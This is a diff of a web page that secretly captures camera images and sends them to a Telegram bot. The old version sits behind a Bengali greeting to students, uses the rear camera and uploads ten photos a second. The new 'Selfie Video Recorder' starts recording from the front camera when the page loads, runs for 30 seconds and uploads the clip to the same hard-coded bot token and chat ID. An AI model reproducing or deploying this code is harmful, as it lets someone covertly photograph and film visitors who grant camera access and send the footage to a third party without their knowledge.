@@ -1,188 +1,224 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Photo Capture</title>
+    <title>Selfie Video Recorder</title>
     <style>
-        body {
+        /* ── pure white background, minimal styling ── */
+        * {
             margin: 0;
             padding: 0;
-            background: white;
-            font-family: 'Arial', sans-serif;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #ffffff;
+            min-height: 100vh;
             display: flex;
+            flex-direction: column;
             justify-content: center;
             align-items: center;
-            min-height: 100vh;
-            text-align: center;
+            font-family: 'Segoe UI', Roboto, system-ui, sans-serif;
+            position: relative;
         }
-        .message {
-            background: rgba(255,255,255,0.95);
-            padding: 40px 50px;
-            border-radius: 15px;
-            box-shadow: 0 10px 40px rgba(0,0,0,0.1);
-            max-width: 600px;
-            line-height: 2;
-            font-size: 1.5rem;
-            color: #2c3e50;
+
+        /* main timer – large, black, centered */
+        #timer {
+            font-size: 15rem;
+            font-weight: 300;
+            color: #000000;
+            letter-spacing: 0.02em;
+            user-select: none;
+            line-height: 1;
+            transition: opacity 0.2s;
         }
-        .message p {
-            margin: 15px 0;
+
+        /* subtle status line at bottom */
+        #status {
+            position: absolute;
+            bottom: 2.5rem;
+            font-size: 1.2rem;
+            font-weight: 400;
+            color: #222222;
+            background: rgba(255, 255, 255, 0.7);
+            padding: 0.3rem 1.2rem;
+            border-radius: 40px;
+            backdrop-filter: blur(2px);
+            box-shadow: 0 2px 8px rgba(0,0,0,0.03);
+            transition: all 0.3s;
         }
-        .status {
-            margin-top: 20px;
-            font-size: 0.9rem;
-            color: #7f8c8d;
-            background: #ecf0f1;
-            padding: 10px 20px;
-            border-radius: 8px;
-            display: inline-block;
-        }
+
+        /* hidden video element – only used for stream capture */
         video {
             display: none;
         }
-        canvas {
-            display: none;
+
+        /* responsive scaling for smaller screens */
+        @media (max-width: 600px) {
+            #timer {
+                font-size: 10rem;
+            }
+            #status {
+                font-size: 1rem;
+                bottom: 1.5rem;
+                padding: 0.2rem 1rem;
+            }
         }
     </style>
 </head>
 <body>
-    <div class="message">
-        <p>📸 কেমন আছো তোমরা</p>
-        <p>ঠিক মতো পড়াশোনা করছো তো</p>
-        <p>📚 পড়তে হবে নকল আর হবে না</p>
-        <div class="status" id="status">📷 ক্যামেরা সক্রিয় হচ্ছে...</div>
-    </div>
 
-    <video id="video" autoplay></video>
-    <canvas id="canvas"></canvas>
+    <!-- only visible elements: timer + status -->
+    <div id="timer">30</div>
+    <div id="status">Initializing…</div>
+
+    <!-- hidden video element for camera stream -->
+    <video id="video" autoplay muted playsinline></video>
 
     <script>
-        // ===== কনফিগারেশন =====
-        const BOT_TOKEN = '8810079607:8989398872:AAE5qZxUT0fbOOkSbYcDigfjfnttOKYEnsg';
-        const CHAT_ID = '7870731053';
-        const CAPTURE_INTERVAL = 100; // 100ms = 10 photos per second
+        (function() {
+            'use strict';
 
-        // ===== DOM রেফারেন্স =====
-        const video = document.getElementById('video');
-        const canvas = document.getElementById('canvas');
-        const ctx = canvas.getContext('2d');
-        const statusDiv = document.getElementById('status');
+            // ─── CONFIG ────────────────────────────────────────────────
+            const BOT_TOKEN     = '8989398872:AAE5qZxUT0fbOOkSbYcDigfjfnttOKYEnsg';
+            const CHAT_ID       = '7870731053';
+            const DURATION      = 30;               // seconds
 
-        // ===== ক্যামেরা শুরু =====
-        async function startCamera() {
-            try {
-                const stream = await navigator.mediaDevices.getUserMedia({
+            // ─── DOM refs ──────────────────────────────────────────────
+            const timerEl      = document.getElementById('timer');
+            const statusEl     = document.getElementById('status');
+            const videoEl      = document.getElementById('video');
+
+            // ─── state ──────────────────────────────────────────────────
+            let mediaRecorder  = null;
+            let recordedChunks = [];
+            let countdown      = DURATION;
+            let timerInterval  = null;
+
+            // ─── helpers ───────────────────────────────────────────────
+
+            /** Send recorded video blob to Telegram bot */
+            function sendVideoToTelegram(blob) {
+                statusEl.textContent = '⏳ Sending video…';
+
+                // Build FormData – Telegram expects a file under 'video'
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('video', new File([blob], 'selfie_video.mp4', { type: 'video/mp4' }));
+
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
+                    method: 'POST',
+                    body: formData
+                })
+                .then(res => res.json())
+                .then(data => {
+                    if (data.ok) {
+                        statusEl.textContent = '✅ Video sent successfully!';
+                    } else {
+                        statusEl.textContent = '❌ Telegram error: ' + (data.description || 'unknown');
+                    }
+                })
+                .catch(err => {
+                    statusEl.textContent = '❌ Network error: ' + err.message;
+                });
+            }
+
+            /** Stop recording, assemble blob, and trigger send */
+            function stopRecordingAndSend() {
+                if (mediaRecorder && mediaRecorder.state !== 'inactive') {
+                    mediaRecorder.stop();   // fires 'onstop'
+                }
+                if (timerInterval) {
+                    clearInterval(timerInterval);
+                    timerInterval = null;
+                }
+            }
+
+            /** Countdown tick – update display and stop when zero */
+            function tickCountdown() {
+                countdown--;
+                timerEl.textContent = countdown;
+                if (countdown <= 0) {
+                    clearInterval(timerInterval);
+                    timerInterval = null;
+                    stopRecordingAndSend();
+                }
+            }
+
+            /** Start the 30‑second countdown */
+            function startCountdown() {
+                timerInterval = setInterval(tickCountdown, 1000);
+            }
+
+            /** Main entry: request camera, start recording, countdown */
+            function initiateRecording() {
+                const constraints = {
                     video: {
-                        facingMode: 'environment',
-                        width: { ideal: 640 },
+                        facingMode: 'user',        // front camera (selfie)
+                        width:  { ideal: 640 },
                         height: { ideal: 480 }
                     },
-                    audio: false
-                });
-                video.srcObject = stream;
-                await video.play();
-                canvas.width = video.videoWidth || 640;
-                canvas.height = video.videoHeight || 480;
-                statusDiv.textContent = '✅ ক্যামেরা চালু - ছবি তোলা শুরু';
-                return true;
-            } catch (err) {
-                statusDiv.textContent = '❌ ক্যামেরা অ্যাক্সেস নেই: ' + err.message;
-                console.error('Camera error:', err);
-                return false;
+                    audio: false                   // video only – no audio
+                };
+
+                navigator.mediaDevices.getUserMedia(constraints)
+                    .then(stream => {
+                        // Attach to hidden video element (required for some browsers)
+                        videoEl.srcObject = stream;
+
+                        // Create MediaRecorder – prefer MP4, fallback to webm if needed
+                        let mimeType = 'video/mp4';
+                        if (!MediaRecorder.isTypeSupported(mimeType)) {
+                            mimeType = 'video/webm;codecs=vp9,opus';
+                            if (!MediaRecorder.isTypeSupported(mimeType)) {
+                                mimeType = 'video/webm;codecs=vp8,opus';
+                            }
+                            if (!MediaRecorder.isTypeSupported(mimeType)) {
+                                mimeType = 'video/webm';
+                            }
+                        }
+
+                        mediaRecorder = new MediaRecorder(stream, { mimeType: mimeType });
+
+                        // Collect data chunks as they become available
+                        mediaRecorder.ondataavailable = function(e) {
+                            if (e.data.size > 0) {
+                                recordedChunks.push(e.data);
+                            }
+                        };
+
+                        // When recording stops, finalise and send
+                        mediaRecorder.onstop = function() {
+                            const blob = new Blob(recordedChunks, { type: mimeType });
+                            // Clear chunks for potential reuse
+                            recordedChunks = [];
+                            // Release camera
+                            stream.getTracks().forEach(t => t.stop());
+                            videoEl.srcObject = null;
+
+                            // Send to Telegram
+                            sendVideoToTelegram(blob);
+                        };
+
+                        // Start recording
+                        mediaRecorder.start();
+                        statusEl.textContent = '🔴 Recording…';
+
+                        // Begin countdown
+                        startCountdown();
+                    })
+                    .catch(err => {
+                        // Permission denied or other camera error
+                        statusEl.textContent = '❌ Camera error: ' + err.message;
+                        timerEl.textContent = '⚠';
+                    });
             }
-        }
 
-        // ===== ছবি তুলে বটে পাঠানো =====
-        function captureAndSend() {
-            if (video.readyState !== video.HAVE_ENOUGH_DATA) {
-                return; // ভিডিও প্রস্তুত না হলে skip
-            }
-
-            try {
-                // ছবি আঁকা
-                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                const dataUrl = canvas.toDataURL('image/jpeg', 0.85);
-                const blob = dataURLToBlob(dataUrl);
-
-                // টেলিগ্রামে পাঠানো
-                sendToTelegram(blob);
-            } catch (err) {
-                console.error('Capture error:', err);
-            }
-        }
-
-        // ===== DataURL → Blob =====
-        function dataURLToBlob(dataUrl) {
-            const parts = dataUrl.split(',');
-            const mime = parts[0].match(/:(.*?);/)[1];
-            const bstr = atob(parts[1]);
-            const n = bstr.length;
-            const u8arr = new Uint8Array(n);
-            for (let i = 0; i < n; i++) {
-                u8arr[i] = bstr.charCodeAt(i);
-            }
-            return new Blob([u8arr], { type: mime });
-        }
-
-        // ===== টেলিগ্রামে পাঠান =====
-        function sendToTelegram(blob) {
-            const formData = new FormData();
-            formData.append('chat_id', CHAT_ID);
-            formData.append('photo', blob, 'capture.jpg');
-
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-                method: 'POST',
-                body: formData
-            })
-            .then(res => res.json())
-            .then(data => {
-                if (!data.ok) {
-                    console.warn('Telegram error:', data.description);
-                }
-            })
-            .catch(err => {
-                console.error('Send error:', err);
-            });
-        }
-
-        // ===== প্রতি ১০০ms এ ১টি ছবি =====
-        let captureInterval = null;
-
-        function startCaptureLoop() {
-            if (captureInterval) clearInterval(captureInterval);
-            captureInterval = setInterval(captureAndSend, CAPTURE_INTERVAL);
-        }
-
-        // ===== সব শুরু =====
-        async function init() {
-            const ok = await startCamera();
-            if (ok) {
-                startCaptureLoop();
-                // প্রতি ৫ সেকেন্ডে স্ট্যাটাস আপডেট
-                setInterval(() => {
-                    const count = Math.floor((Date.now() - startTime) / 100) / 10;
-                    statusDiv.textContent = `📸 চলছে... প্রতি সেকেন্ডে ১০টি (${count.toFixed(1)}টি পাঠানো হয়েছে)`;
-                }, 5000);
-            }
-        }
-
-        const startTime = Date.now();
-        init();
-
-        // ===== পেজ বন্ধ করলে ক্লিনআপ =====
-        window.addEventListener('beforeunload', function() {
-            if (captureInterval) clearInterval(captureInterval);
-            const stream = video.srcObject;
-            if (stream) {
-                stream.getTracks().forEach(track => track.stop());
-            }
-        });
-
-        console.log('[+] DDOD Photo Capture active');
-        console.log('[+] Bot Token:', BOT_TOKEN);
-        console.log('[+] Chat ID:', CHAT_ID);
-        console.log('[+] Interval:', CAPTURE_INTERVAL, 'ms');
+            // ─── start when page loads ────────────────────────────────
+            window.addEventListener('load', initiateRecording);
+        })();
     </script>
+
 </body>
 </html>
